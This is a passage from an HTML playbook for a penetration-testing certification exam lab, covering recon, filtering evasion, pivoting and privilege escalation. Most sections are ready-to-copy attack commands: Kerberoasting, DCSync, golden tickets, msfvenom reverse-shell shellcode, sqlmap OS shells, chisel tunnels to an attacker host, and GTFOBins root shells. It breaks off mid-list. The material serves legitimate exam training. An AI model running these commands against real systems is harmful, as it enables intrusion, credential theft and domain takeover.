@@ -1,0 +1,777 @@
+<title>CPENT Exam Playbook</title>
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=IBM+Plex+Sans:ital,wght@0,400;0,500;0,600;0,700;1,400&family=IBM+Plex+Mono:wght@400;500;600&display=swap">
+
+<style>
+  :root{
+    --bg:#f7f5f0;
+    --surface:#ffffff;
+    --surface-2:#eef0ea;
+    --surface-3:#e4e6df;
+    --border:#dcd9ce;
+    --text:#1c2024;
+    --text-dim:#5c6570;
+    --text-faint:#8a9199;
+    --accent:#a8631f;
+    --accent-soft:#f0e0cc;
+    --accent-2:#2f7a78;
+    --accent-2-soft:#dcefed;
+    --danger:#a23a26;
+    --danger-soft:#f6e2dc;
+    --success:#3f6b31;
+    --success-soft:#e2ecdc;
+    --code-bg:#1c2024;
+    --code-text:#e8ecf1;
+    --code-accent:#e0a458;
+    --shadow: 0 1px 2px rgba(28,32,36,0.06), 0 4px 16px rgba(28,32,36,0.05);
+  }
+
+  @media (prefers-color-scheme: dark){
+    :root:not([data-theme="light"]){
+      --bg:#0e1114; --surface:#171b20; --surface-2:#1e232a; --surface-3:#262c34;
+      --border:#2c333c; --text:#e8ecf1; --text-dim:#a4adb8; --text-faint:#707a85;
+      --accent:#e0a458; --accent-soft:#3a2e1c; --accent-2:#6ec4c1; --accent-2-soft:#1a3634;
+      --danger:#e2795f; --danger-soft:#3a231d; --success:#8fbb7a; --success-soft:#233324;
+      --code-bg:#0b0d10; --code-text:#e8ecf1; --code-accent:#e0a458;
+      --shadow: 0 1px 2px rgba(0,0,0,0.3), 0 8px 24px rgba(0,0,0,0.35);
+    }
+  }
+  :root[data-theme="dark"]{
+    --bg:#0e1114; --surface:#171b20; --surface-2:#1e232a; --surface-3:#262c34;
+    --border:#2c333c; --text:#e8ecf1; --text-dim:#a4adb8; --text-faint:#707a85;
+    --accent:#e0a458; --accent-soft:#3a2e1c; --accent-2:#6ec4c1; --accent-2-soft:#1a3634;
+    --danger:#e2795f; --danger-soft:#3a231d; --success:#8fbb7a; --success-soft:#233324;
+    --code-bg:#0b0d10; --code-text:#e8ecf1; --code-accent:#e0a458;
+    --shadow: 0 1px 2px rgba(0,0,0,0.3), 0 8px 24px rgba(0,0,0,0.35);
+  }
+
+  *{ box-sizing:border-box; }
+  html{ scroll-behavior:smooth; }
+  body{
+    margin:0; background:var(--bg); color:var(--text);
+    font-family:"IBM Plex Sans", ui-sans-serif, system-ui, sans-serif;
+    line-height:1.55; font-size:15.5px;
+  }
+  ::selection{ background:var(--accent-soft); }
+  h1,h2,h3,h4{ font-family:"IBM Plex Sans", ui-sans-serif, sans-serif; text-wrap:balance; line-height:1.2; margin:0 0 .5em; }
+  code, .mono, .cmd, kbd{ font-family:"IBM Plex Mono", ui-monospace, "SF Mono", Consolas, monospace; }
+  p{ margin:0 0 1em; color:var(--text-dim); max-width:68ch; }
+  a{ color:var(--accent-2); }
+
+  .shell{ display:grid; grid-template-columns: 272px minmax(0,1fr); min-height:100vh; }
+  @media (max-width: 880px){ .shell{ grid-template-columns: 1fr; } .sidebar{ position:static; height:auto; border-right:none; border-bottom:1px solid var(--border); } }
+
+  .sidebar{ position:sticky; top:0; height:100vh; overflow-y:auto; border-right:1px solid var(--border); background:var(--surface); padding:20px 16px 32px; }
+  .brand{ display:flex; align-items:baseline; gap:8px; padding:4px 8px 16px; border-bottom:1px solid var(--border); margin-bottom:14px; }
+  .brand .mark{ font-size:20px; }
+  .brand .name{ font-weight:700; font-size:15px; letter-spacing:.2px; }
+  .brand .sub{ font-size:11px; color:var(--text-faint); text-transform:uppercase; letter-spacing:.08em; }
+
+  .progress-wrap{ padding:0 8px 16px; }
+  .progress-label{ display:flex; justify-content:space-between; font-size:11px; color:var(--text-faint); text-transform:uppercase; letter-spacing:.07em; margin-bottom:6px; }
+  .progress-track{ height:6px; border-radius:99px; background:var(--surface-3); overflow:hidden; }
+  .progress-fill{ height:100%; background:linear-gradient(90deg, var(--accent-2), var(--accent)); width:0%; transition:width .3s ease; }
+
+  nav.toc{ display:flex; flex-direction:column; gap:1px; }
+  nav.toc a{ display:flex; align-items:center; gap:9px; text-decoration:none; color:var(--text-dim); font-size:13px; padding:6px 8px; border-radius:7px; border-left:2px solid transparent; }
+  nav.toc a:hover{ background:var(--surface-2); color:var(--text); }
+  nav.toc a.active{ background:var(--accent-soft); color:var(--accent); border-left-color:var(--accent); font-weight:600; }
+  nav.toc a .num{ font-family:"IBM Plex Mono",monospace; font-size:11px; color:var(--text-faint); width:18px; flex:none; }
+  nav.toc a.active .num{ color:var(--accent); }
+
+  main{ padding: 40px clamp(20px,4vw,64px) 120px; max-width: 1000px; }
+  header.hero{ margin-bottom:36px; }
+  header.hero .eyebrow{ font-size:12px; text-transform:uppercase; letter-spacing:.1em; color:var(--accent-2); font-weight:600; margin-bottom:10px; }
+  header.hero h1{ font-size:clamp(28px,4vw,38px); margin-bottom:10px; }
+  header.hero p.lede{ max-width:64ch; color:var(--text-dim); font-size:16px; }
+  .hero-meta{ display:flex; flex-wrap:wrap; gap:10px; margin-top:18px; }
+  .pill{ display:inline-flex; align-items:center; gap:6px; font-size:12.5px; padding:5px 11px; border-radius:99px; background:var(--surface-2); border:1px solid var(--border); color:var(--text-dim); }
+  .pill.warn{ background:var(--danger-soft); color:var(--danger); border-color:transparent; }
+
+  section.block{ margin-bottom:52px; scroll-margin-top: 24px; }
+  .block-head{ display:flex; align-items:baseline; gap:12px; margin-bottom:16px; }
+  .block-head .idx{ font-family:"IBM Plex Mono",monospace; color:var(--accent-2); font-size:14px; font-weight:600; }
+  .block-head h2{ font-size:22px; }
+  section.block > p.desc{ margin-top:-8px; margin-bottom:18px; }
+
+  .card{ background:var(--surface); border:1px solid var(--border); border-radius:12px; padding:20px 22px; box-shadow:var(--shadow); }
+  .stack{ display:flex; flex-direction:column; gap:14px; }
+  .grid-2{ display:grid; grid-template-columns:1fr 1fr; gap:16px; }
+  .grid-3{ display:grid; grid-template-columns:repeat(3,1fr); gap:16px; }
+  @media (max-width:720px){ .grid-2, .grid-3{ grid-template-columns:1fr; } }
+
+  h3.step-title{ font-size:14.5px; font-weight:600; margin-bottom:4px; }
+  ol.steps{ margin:0; padding-left:22px; display:flex; flex-direction:column; gap:9px; }
+  ol.steps li{ color:var(--text-dim); padding-left:2px; }
+  ol.steps li strong{ color:var(--text); }
+  ol.steps li::marker{ color:var(--accent-2); font-weight:600; font-family:"IBM Plex Mono",monospace; }
+  ul.plain{ margin:0; padding-left:18px; display:flex; flex-direction:column; gap:7px; }
+  ul.plain li{ color:var(--text-dim); font-size:13.8px; }
+  ul.plain li::marker{ color:var(--accent-2); }
+  ul.plain li strong{ color:var(--text); }
+
+  .code-wrap{ position:relative; margin:10px 0; }
+  pre.code{ background:var(--code-bg); color:var(--code-text); border-radius:10px; padding:14px 44px 14px 16px; overflow-x:auto; font-size:12.6px; line-height:1.65; border:1px solid var(--border); }
+  pre.code .c1{ color:var(--text-faint); }
+  pre.code .fl{ color:var(--code-accent); }
+  .copy-btn{ position:absolute; top:9px; right:9px; background:var(--surface-3); color:var(--text-dim); border:1px solid var(--border); border-radius:6px; font-size:11px; padding:4px 8px; cursor:pointer; font-family:"IBM Plex Mono",monospace; }
+  .copy-btn:hover{ color:var(--text); }
+  .copy-btn:focus-visible, a:focus-visible, nav.toc a:focus-visible{ outline:2px solid var(--accent-2); outline-offset:2px; }
+
+  table.ref{ width:100%; border-collapse:collapse; font-size:13.3px; }
+  table.ref th{ text-align:left; font-size:11px; text-transform:uppercase; letter-spacing:.06em; color:var(--text-faint); border-bottom:1px solid var(--border); padding:6px 10px; }
+  table.ref td{ padding:8px 10px; border-bottom:1px solid var(--border); color:var(--text-dim); vertical-align:top; }
+  table.ref td code, table.ref td .mono{ color:var(--text); }
+  table.ref tr:last-child td{ border-bottom:none; }
+  .num-col{ font-variant-numeric:tabular-nums; }
+  .tblwrap{ overflow-x:auto; }
+
+  .zone-card{ background:var(--surface); border:1px solid var(--border); border-radius:12px; padding:20px; box-shadow:var(--shadow); display:flex; flex-direction:column; gap:12px; }
+  .zone-card .zone-head{ display:flex; align-items:center; gap:10px; }
+  .zone-badge{ width:30px; height:30px; border-radius:8px; display:flex; align-items:center; justify-content:center; background:var(--accent-2-soft); color:var(--accent-2); font-weight:700; font-size:12px; flex:none; font-family:"IBM Plex Mono",monospace; }
+  .zone-card h3{ font-size:16px; }
+  .zone-obj{ font-size:13px; color:var(--text-dim); border-left:2px solid var(--accent-2); padding-left:10px; }
+  .zone-phase-label{ font-size:11px; text-transform:uppercase; letter-spacing:.06em; color:var(--text-faint); margin:2px 0 6px; }
+
+  .callout{ border-radius:12px; padding:16px 18px; border:1px solid var(--border); display:flex; gap:12px; align-items:flex-start; }
+  .callout.tip{ background:var(--accent-2-soft); border-color:transparent; }
+  .callout.warn{ background:var(--danger-soft); border-color:transparent; }
+  .callout .glyph{ font-family:"IBM Plex Mono",monospace; font-weight:700; font-size:13px; width:22px; height:22px; border-radius:6px; flex:none; display:flex; align-items:center; justify-content:center; }
+  .callout.tip .glyph{ background:var(--accent-2); color:var(--surface); }
+  .callout.warn .glyph{ background:var(--danger); color:var(--surface); }
+  .callout p{ margin:0; color:var(--text); font-size:13.8px; max-width:72ch; }
+  .callout p+p{ margin-top:6px; }
+
+  .timeline{ display:flex; flex-direction:column; }
+  .tl-row{ display:grid; grid-template-columns: 108px 1fr; gap:16px; padding:14px 0; border-top:1px solid var(--border); }
+  .tl-row:first-child{ border-top:none; }
+  .tl-hours{ font-family:"IBM Plex Mono",monospace; font-size:13px; color:var(--accent); font-weight:600; white-space:nowrap; }
+  .tl-body h4{ font-size:14px; margin-bottom:4px; }
+  .tl-body p{ font-size:13.5px; margin:0; }
+
+  .checklist{ display:flex; flex-direction:column; gap:9px; }
+  .chk{ display:flex; align-items:flex-start; gap:10px; font-size:13.8px; color:var(--text-dim); cursor:pointer; }
+  .chk input{ margin-top:3px; accent-color:var(--accent-2); flex:none; }
+  .chk span.done-text{ text-decoration:line-through; color:var(--text-faint); }
+
+  .kv{ display:grid; grid-template-columns: max-content 1fr; gap:6px 16px; font-size:13.5px; }
+  .kv dt{ color:var(--text-faint); }
+  .kv dd{ margin:0; color:var(--text); }
+
+  .footer-note{ margin-top:60px; padding-top:20px; border-top:1px solid var(--border); color:var(--text-faint); font-size:12.5px; }
+  .subhead{ font-size:12px; font-weight:700; text-transform:uppercase; letter-spacing:.06em; color:var(--accent); margin:18px 0 8px; }
+  .subhead:first-child{ margin-top:0; }
+</style>
+
+<div class="shell">
+  <aside class="sidebar">
+    <div class="brand">
+      <span class="mark">🧭</span>
+      <div><div class="name">CPENT Playbook</div><div class="sub">Full Reference</div></div>
+    </div>
+
+    <div class="progress-wrap">
+      <div class="progress-label"><span>Progress</span><span id="progress-pct">0%</span></div>
+      <div class="progress-track"><div class="progress-fill" id="progress-fill"></div></div>
+    </div>
+
+    <nav class="toc" id="toc">
+      <a href="#start"><span class="num">01</span>Exam start procedure</a>
+      <a href="#setup"><span class="num">02</span>First 15 minutes</a>
+      <a href="#targetdb"><span class="num">03</span>Target database</a>
+      <a href="#mindset"><span class="num">04</span>The filtering mindset</a>
+      <a href="#recon"><span class="num">05</span>Recon &amp; enumeration</a>
+      <a href="#zones"><span class="num">06</span>Zone playbooks</a>
+      <a href="#pivot"><span class="num">07</span>Pivoting reference</a>
+      <a href="#privesc"><span class="num">08</span>Privilege escalation</a>
+      <a href="#shells"><span class="num">09</span>Reverse shells</a>
+      <a href="#transfer"><span class="num">10</span>File transfer</a>
+      <a href="#creds"><span class="num">11</span>Credential attacks</a>
+      <a href="#evidence"><span class="num">12</span>Evidence discipline</a>
+      <a href="#report"><span class="num">13</span>Report &amp; submission</a>
+      <a href="#timeboxing"><span class="num">14</span>Time-boxing strategy</a>
+      <a href="#rules"><span class="num">15</span>Rules you cannot break</a>
+    </nav>
+  </aside>
+
+  <main>
+    <header class="hero">
+      <div class="eyebrow">CPENT / LPT Master — Full Operational Reference</div>
+      <h1>The CPENT Exam Playbook</h1>
+      <p class="lede">Everything from clicking "Begin My Exam Now" to submitting your report — portal steps, the filtering-evasion mindset, every zone's commands, pivoting, privesc, shells, transfers, credential attacks, and the report structure. One page, nothing else needed.</p>
+      <div class="hero-meta">
+        <span class="pill">24h single session, or 2×12h</span>
+        <span class="pill">5 zones: AD · Binary · IoT · Web · CTF</span>
+        <span class="pill warn">Report submission is mandatory to pass</span>
+      </div>
+    </header>
+
+    <!-- 01 -->
+    <section class="block" id="start">
+      <div class="block-head"><span class="idx">01</span><h2>Exam start procedure</h2></div>
+      <div class="card">
+        <ol class="steps">
+          <li><strong>Choose your format</strong> — single 24-hour session, or two 12-hour sessions — then click <strong>Begin My Exam Now</strong>.</li>
+          <li><strong>Photo ID check</strong> — hold it steady to the camera for a full 5 seconds. Good lighting, no glare, no blur.</li>
+          <li><strong>Prepare Exam Range</strong> — a share prompt appears. Choose the <strong>Entire screen</strong> tab, select the thumbnail, click Share.</li>
+          <li><strong>Click here</strong> to build the lab environment. Takes roughly 5 minutes.</li>
+          <li><strong>Download your VPN credentials</strong> once setup succeeds, then click Back to return to the dashboard.</li>
+          <li>Import the credentials file into your VPN client.</li>
+          <li><strong>Launch Exam</strong> → Continue → share <strong>Entire screen</strong> again when prompted.</li>
+          <li>On the exam screen, note the countdown timer and challenge categories — then immediately click <strong>Download Templates</strong> for the report before you forget.</li>
+        </ol>
+        <div class="callout warn" style="margin-top:16px;">
+          <span class="glyph">!</span>
+          <div><p>Re-running "Prepare Exam Range" for the same session doesn't build a second lab — the system detects the running environment and just tells you it already exists. Don't panic if that happens.</p></div>
+        </div>
+      </div>
+    </section>
+
+    <!-- 02 -->
+    <section class="block" id="setup">
+      <div class="block-head"><span class="idx">02</span><h2>First 15 minutes</h2></div>
+      <div class="code-wrap">
+        <button class="copy-btn" onclick="copyBlock(this)">copy</button>
+        <pre class="code"><span class="c1"># connect to the exam VPN</span>
+sudo openvpn ~/Downloads/*.ovpn &
+ip a show tun0                          <span class="c1"># confirm you have a tun0 address</span>
+
+<span class="c1"># sanity-check your own toolkit before relying on it</span>
+./install_deps.sh check
+
+<span class="c1"># start your own countdown + auto-backup every 10 min</span>
+./cpent.sh <span class="fl">&lt;ANY_IP&gt;</span> exam <span class="fl">24</span>     <span class="c1"># or 12 for a half-session</span>
+
+<span class="c1"># scaffold scope notes / ROE for your own records</span>
+./modules/reporting/roe_template.sh ./output/session "CPENT Exam"</pre>
+      </div>
+      <div class="callout tip"><span class="glyph">i</span><div><p>Do this before opening a single Nmap tab. A toolkit bug costs you an hour later; this costs you two minutes now.</p></div></div>
+    </section>
+
+    <!-- 03 -->
+    <section class="block" id="targetdb">
+      <div class="block-head"><span class="idx">03</span><h2>Target database</h2></div>
+      <p class="desc">Build this before anything else and update it constantly — it's the artifact that keeps a 24-hour engagement coherent.</p>
+      <div class="card tblwrap">
+        <table class="ref">
+          <thead><tr><th>IP</th><th>Zone</th><th>Filtering seen</th><th>Ports / services</th><th>Status</th><th>Notes</th></tr></thead>
+          <tbody>
+            <tr><td class="mono">10.x.x.x</td><td>AD</td><td>closed vs filtered?</td><td>—</td><td>unstarted</td><td>DC likely not directly reachable</td></tr>
+            <tr><td class="mono">10.x.x.x</td><td>Web</td><td>—</td><td>—</td><td>unstarted</td><td>—</td></tr>
+            <tr><td class="mono">…</td><td>…</td><td>…</td><td>…</td><td>…</td><td>—</td></tr>
+          </tbody>
+        </table>
+      </div>
+      <p style="margin-top:10px;">Prioritize rows by <em>access complexity</em>, <em>filtering encountered</em>, and <em>likely attack vector</em>.</p>
+      <div class="callout tip"><span class="glyph">i</span><div><p><strong>First thing on every shell you land:</strong> <code>ip a ; ip route ; arp -a</code> (Linux) or <code>ipconfig /all ; route print ; arp -a</code> (Windows) — that's how you find the next pivot target.</p></div></div>
+    </section>
+
+    <!-- 04 -->
+    <section class="block" id="mindset">
+      <div class="block-head"><span class="idx">04</span><h2>The filtering mindset — "go deeper"</h2></div>
+      <p class="desc">The official guide spends five pages on this — it's the actual skill being tested. Default scans are built to fail here.</p>
+      <div class="grid-2">
+        <div class="card">
+          <h3 class="step-title">Read the response, not just the port state</h3>
+          <div class="kv">
+            <dt>Closed</dt><dd>Good news — the host is alive and reachable.</dd>
+            <dt>Filtered</dt><dd>No reply at all — don't burn time here yet.</dd>
+            <dt>ICMP Type 3 / Code 13</dt><dd>Administratively prohibited — a Cisco router doing stateless filtering.</dd>
+          </div>
+        </div>
+        <div class="card">
+          <h3 class="step-title">Exploit a weak stateless rule</h3>
+          <p style="margin-bottom:10px;">Mimic the expected traffic pattern of an allowed protocol — active FTP's data channel uses source port 20:</p>
+          <div class="code-wrap" style="margin:0;">
+            <button class="copy-btn" onclick="copyBlock(this)">copy</button>
+            <pre class="code">nmap -Pn -sS -g <span class="fl">20</span> -p <span class="fl">&lt;PORT&gt;</span> <span class="fl">&lt;TARGET&gt;</span>
+nmap -Pn -sS --source-port <span class="fl">20</span> -p1-1000 <span class="fl">&lt;TARGET&gt;</span></pre>
+          </div>
+        </div>
+      </div>
+      <div class="callout tip" style="margin-top:16px;">
+        <span class="glyph">▸</span>
+        <div><p>Toolkit reference for exactly this: <code>./modules/network/perimeter_evasion.sh firewall</code> and <code>router</code>. An exposed ICMP unreachable message is itself a finding — document it.</p></div>
+      </div>
+    </section>
+
+    <!-- 05 -->
+    <section class="block" id="recon">
+      <div class="block-head"><span class="idx">05</span><h2>Recon &amp; enumeration</h2></div>
+      <div class="code-wrap">
+        <button class="copy-btn" onclick="copyBlock(this)">copy</button>
+        <pre class="code"><span class="c1"># automated pass — TCP full-range + parallel UDP + service enum + vuln scan</span>
+./cpent.sh <span class="fl">&lt;IP&gt;</span> full
+
+<span class="c1"># manual tuning when the automated pass comes back empty</span>
+nmap -sn <span class="fl">10.10.10.0/24</span> -oN hosts.txt                       <span class="c1"># host discovery</span>
+nmap -Pn -sS -p- --min-rate 2000 -T4 <span class="fl">&lt;IP&gt;</span> -oN allports.txt
+nmap -Pn -sS -p- --min-rate 2000 -T2 <span class="fl">&lt;IP&gt;</span>                <span class="c1"># slower, more polite</span>
+nmap -sC -sV -p <span class="fl">&lt;PORTS&gt;</span> <span class="fl">&lt;IP&gt;</span> -oN services.txt
+nmap --script 'smb-vuln-*' -p445 <span class="fl">&lt;IP&gt;</span>
+nmap -sU --top-ports 50 <span class="fl">&lt;IP&gt;</span>
+nmap -Pn -sS -f --mtu 16 <span class="fl">&lt;IP&gt;</span>                            <span class="c1"># fragment past simple filters</span>
+nmap -Pn -sA -p1-1000 <span class="fl">&lt;IP&gt;</span>                              <span class="c1"># ACK scan, map stateless rules</span>
+
+<span class="c1"># SMB / SNMP / web dirs</span>
+enum4linux-ng -A <span class="fl">&lt;IP&gt;</span>
+smbmap -H <span class="fl">&lt;IP&gt;</span> ; crackmapexec smb <span class="fl">&lt;IP&gt;</span> -u '' -p ''
+snmpwalk -v2c -c public <span class="fl">&lt;IP&gt;</span>
+gobuster dir -u http://<span class="fl">&lt;IP&gt;</span> -w directory-list-2.3-medium.txt -x php,html,txt
+
+<span class="c1"># domain target? subdomain enum runs automatically inside `full`</span>
+./cpent.sh <span class="fl">&lt;domain&gt;</span> full</pre>
+      </div>
+    </section>
+
+    <!-- 06 -->
+    <section class="block" id="zones">
+      <div class="block-head"><span class="idx">06</span><h2>Zone playbooks</h2></div>
+      <p class="desc">Objectives quoted from the official exam guide; commands are the actual attack chain per zone.</p>
+
+      <div class="grid-3" style="margin-bottom:16px;">
+        <div class="zone-card">
+          <div class="zone-head"><span class="zone-badge">AD</span><h3>Active Directory</h3></div>
+          <p class="zone-obj">The Domain Controller is unlikely to be directly accessible — you'll need to pivot through another host into the forest.</p>
+          <div class="code-wrap" style="margin:0;">
+            <button class="copy-btn" onclick="copyBlock(this)">copy</button>
+            <pre class="code"><span class="c1"># recon</span>
+proxychains bloodhound-python -u <span class="fl">user</span> -p '<span class="fl">pass</span>' -d <span class="fl">lab.com</span> -c all -ns <span class="fl">&lt;DC&gt;</span>
+proxychains crackmapexec smb <span class="fl">&lt;DC&gt;</span> -u <span class="fl">user</span> -p <span class="fl">pass</span> --users --groups --pass-pol
+./modules/ad/adrecon_powerview_helper.sh all
+
+<span class="c1"># kerberoast</span>
+proxychains GetUserSPNs.py <span class="fl">lab.com/user:'pass'</span> -dc-ip <span class="fl">&lt;DC&gt;</span> -request
+hashcat -m 13100 tgs.hash rockyou.txt
+
+<span class="c1"># AS-REP roast (no creds needed)</span>
+proxychains GetNPUsers.py <span class="fl">lab.com/</span> -usersfile users.txt -no-pass -dc-ip <span class="fl">&lt;DC&gt;</span>
+hashcat -m 18200 asrep.hash rockyou.txt
+
+<span class="c1"># pass-the-hash / DCSync / golden ticket</span>
+proxychains evil-winrm -i <span class="fl">&lt;TARGET&gt;</span> -u admin -H <span class="fl">&lt;NTLM&gt;</span>
+proxychains secretsdump.py <span class="fl">lab.com/admin:'pass'</span>@<span class="fl">&lt;DC&gt;</span> -just-dc
+mimikatz # kerberos::golden /user:Administrator /domain:<span class="fl">lab.com</span> /sid:<span class="fl">&lt;SID&gt;</span> /krbtgt:<span class="fl">&lt;HASH&gt;</span> /ptt</pre>
+          </div>
+        </div>
+
+        <div class="zone-card">
+          <div class="zone-head"><span class="zone-badge">BIN</span><h3>Binaries</h3></div>
+          <p class="zone-obj">Identify the filtering device, map the attack surface, gain access to the filtered segment, then reverse-engineer the binary to root.</p>
+          <div class="code-wrap" style="margin:0;">
+            <button class="copy-btn" onclick="copyBlock(this)">copy</button>
+            <pre class="code">./modules/binary/bof_helper.sh fuzz          <span class="c1"># find the crash first</span>
+
+<span class="c1"># offset</span>
+msf-pattern_create -l 2000
+msf-pattern_offset -l 2000 -q <span class="fl">&lt;EIP&gt;</span>
+
+<span class="c1"># bad chars: send \x01-\xff, diff in debugger, drop mangled bytes
+# JMP ESP</span>
+!mona modules ; !mona find -s '\xff\xe4' -m <span class="fl">&lt;module&gt;</span>
+
+<span class="c1"># shellcode</span>
+msfvenom -p windows/shell_reverse_tcp LHOST=<span class="fl">&lt;IP&gt;</span> LPORT=443 -f python -b '\x00\x0a\x0d' EXITFUNC=thread -v sc
+
+<span class="c1"># exploit shape</span>
+payload = b'A'*OFFSET + JMP_ESP(LE) + b'\x90'*16 + shellcode
+
+<span class="c1"># if NX/DEP is on</span>
+ROPgadget --binary ./bin --ropchain</pre>
+          </div>
+        </div>
+
+        <div class="zone-card">
+          <div class="zone-head"><span class="zone-badge">IOT</span><h3>IoT</h3></div>
+          <p class="zone-obj">Map the attack surface, gain access, then reverse the firmware — watch for hard-coded credentials.</p>
+          <div class="code-wrap" style="margin:0;">
+            <button class="copy-btn" onclick="copyBlock(this)">copy</button>
+            <pre class="code">nmap -sV -p 23,80,443,554,1883,1900,5683,502 <span class="fl">&lt;DEVICE&gt;</span>
+./modules/iot/iot_enum.sh <span class="fl">&lt;IP&gt;</span>
+
+<span class="c1"># firmware</span>
+binwalk -e firmware.bin
+./modules/iot/firmware_analysis.sh <span class="fl">&lt;firmware.bin&gt;</span>
+grep -rIn 'password\|admin\|api_key\|token' squashfs-root/
+strings firmware.bin | grep -i 'passwd\|telnet\|http\|key'
+
+<span class="c1"># emulate an extracted binary</span>
+qemu-arm -L squashfs-root ./squashfs-root/usr/bin/<span class="fl">&lt;binary&gt;</span>
+
+<span class="c1"># common wins: default creds, hardcoded secrets, cmd injection in web UI</span></pre>
+          </div>
+        </div>
+
+        <div class="zone-card">
+          <div class="zone-head"><span class="zone-badge">WEB</span><h3>Web</h3></div>
+          <p class="zone-obj">Multiple web application vulnerabilities and misconfigurations — exploit to own the server, then find the secret keys.</p>
+          <div class="code-wrap" style="margin:0;">
+            <button class="copy-btn" onclick="copyBlock(this)">copy</button>
+            <pre class="code">whatweb http://<span class="fl">&lt;WEB&gt;</span>
+./modules/web/cms_detect.sh http://<span class="fl">&lt;WEB&gt;</span>
+./modules/web/web_fuzzer.sh http://<span class="fl">&lt;WEB&gt;</span> all
+
+<span class="c1"># WordPress</span>
+wpscan --url http://<span class="fl">&lt;WEB&gt;</span> --enumerate u,vp
+wpscan --url http://<span class="fl">&lt;WEB&gt;</span> -U admin -P rockyou.txt
+
+<span class="c1"># SQLi</span>
+sqlmap -u 'http://<span class="fl">&lt;WEB&gt;</span>/page?id=1' --batch --dbs
+sqlmap -u 'http://<span class="fl">&lt;WEB&gt;</span>/page?id=1' --os-shell
+
+<span class="c1"># this is the intended CPENT path: web DMZ -> internal AD range
+# the moment you get a shell: ip a  ->  pivot inward</span></pre>
+          </div>
+        </div>
+
+        <div class="zone-card">
+          <div class="zone-head"><span class="zone-badge">CTF</span><h3>CTF</h3></div>
+          <p class="zone-obj">Linux and web-based misconfigurations — own the servers, then pivot through the internal network to find the secret keys.</p>
+          <div class="code-wrap" style="margin:0;">
+            <button class="copy-btn" onclick="copyBlock(this)">copy</button>
+            <pre class="code">./modules/privesc/linux_privesc.sh
+./modules/network/chisel_helper.sh rev-socks <span class="fl">&lt;KALI_IP&gt;</span> <span class="fl">8000</span></pre>
+          </div>
+        </div>
+
+        <div class="zone-card" style="justify-content:center;">
+          <div class="zone-head"><span class="zone-badge">↺</span><h3>Between zones</h3></div>
+          <p class="zone-obj">Every foothold check: second NIC, internal DNS, cached credentials. That's your next pivot target — log it in the database immediately.</p>
+        </div>
+      </div>
+    </section>
+
+    <!-- 07 -->
+    <section class="block" id="pivot">
+      <div class="block-head"><span class="idx">07</span><h2>Pivoting reference — the score multiplier</h2></div>
+      <div class="code-wrap">
+        <button class="copy-btn" onclick="copyBlock(this)">copy</button>
+        <pre class="code"><span class="c1"># SSH dynamic SOCKS</span>
+ssh -fN -D 1080 <span class="fl">user@PIVOT</span>
+proxychains nmap -sT -Pn -p 445,3389,80 <span class="fl">&lt;INTERNAL&gt;</span>
+
+<span class="c1"># SSH local forward</span>
+ssh -N -L 4445:<span class="fl">&lt;INTERNAL&gt;</span>:445 <span class="fl">user@PIVOT</span>
+
+<span class="c1"># SSH remote forward (catch an internal reverse shell)</span>
+ssh -N -R 4444:127.0.0.1:4444 <span class="fl">user@PIVOT</span>
+
+<span class="c1"># SSH ProxyJump (double pivot)</span>
+ssh -J <span class="fl">user@PIVOT1</span> -D 1081 <span class="fl">user@PIVOT2</span>
+
+<span class="c1"># Chisel reverse SOCKS (most reliable)</span>
+<span class="c1"># ATTACKER:</span> chisel server -p 443 --reverse
+<span class="c1"># PIVOT:   </span> chisel client <span class="fl">&lt;ATTACKER&gt;</span>:443 R:socks
+./modules/network/chisel_helper.sh rev-socks <span class="fl">&lt;ATTACKER_IP&gt;</span> <span class="fl">443</span>
+
+<span class="c1"># Ligolo-ng (full L3 pivot)</span>
+./modules/network/ligolo_helper.sh
+
+<span class="c1"># Meterpreter autoroute</span>
+run autoroute -s <span class="fl">172.16.20.0/24</span> ; background
+use auxiliary/server/socks_proxy ; set SRVPORT 1080 ; run
+
+<span class="c1"># Socat / Windows netsh</span>
+socat TCP-LISTEN:445,fork TCP:<span class="fl">&lt;INTERNAL&gt;</span>:445
+netsh interface portproxy add v4tov4 listenport=8888 connectaddress=<span class="fl">&lt;INTERNAL&gt;</span> connectport=80
+
+<span class="c1"># proxied full scan through cpent.sh</span>
+./cpent.sh <span class="fl">&lt;IP&gt;</span> full --proxy 127.0.0.1:1080</pre>
+      </div>
+      <div class="callout warn">
+        <span class="glyph">!</span>
+        <div>
+          <p>nmap over SOCKS MUST use <code>-sT -Pn</code> (no SYN, no ping).</p>
+          <p>Set LHOST to the pivot's <strong>internal</strong> NIC for reverse shells fired from inside the segment.</p>
+          <p>Test the tunnel first: <code>proxychains curl http://&lt;INTERNAL&gt;</code></p>
+        </div>
+      </div>
+    </section>
+
+    <!-- 08 -->
+    <section class="block" id="privesc">
+      <div class="block-head"><span class="idx">08</span><h2>Privilege escalation</h2></div>
+      <div class="grid-2">
+        <div class="card">
+          <h3 class="step-title">Linux</h3>
+          <div class="code-wrap" style="margin:0;">
+            <button class="copy-btn" onclick="copyBlock(this)">copy</button>
+            <pre class="code">id ; sudo -l ; uname -a ; cat /etc/os-release
+find / -perm -4000 -type f 2>/dev/null        <span class="c1"># SUID</span>
+getcap -r / 2>/dev/null                       <span class="c1"># capabilities</span>
+cat /etc/crontab ; ls -la /etc/cron.*
+ss -tulpen
+grep -rIl 'password' /var/www /home /opt 2>/dev/null
+./linpeas.sh -a
+./modules/privesc/linux_privesc.sh</pre>
+          </div>
+          <div class="subhead">Common wins</div>
+          <ul class="plain">
+            <li><strong>sudo GTFOBins:</strong> <code>sudo -l</code> → <code>sudo find . -exec /bin/sh \;</code></li>
+            <li><strong>SUID GTFOBins:</strong> <code>/usr/bin/find . -exec /bin/sh -p \;</code></li>
+            <li><strong>Capabilities:</strong> <code>python3 -c 'import os;os.setuid(0);os.system("/bin/sh")'</code></li>
+            <li>Writable cron / PATH hijack</li>
+          </ul>
+        </div>
+        <div class="card">
+          <h3 class="step-title">Windows</h3>
+          <div class="code-wrap" style="margin:0;">
+            <button class="copy-btn" onclick="copyBlock(this)">copy</button>
+            <pre class="code">whoami /priv & whoami /groups & systeminfo
+.\winPEASx64.exe
+powershell -ep bypass ". .\PowerUp.ps1; Invoke-AllChecks"
+./modules/privesc/windows_privesc.sh</pre>
+          </div>
+          <div class="subhead">Common wins</div>
+          <ul class="plain">
+            <li><strong>SeImpersonatePrivilege</strong> → <code>PrintSpoofer.exe -i -c cmd</code></li>
+            <li>Unquoted service path with a writable directory</li>
+            <li>Weak service perms → <code>sc config &lt;svc&gt; binPath= "cmd /c ..."</code></li>
+            <li>AlwaysInstallElevated → msfvenom MSI</li>
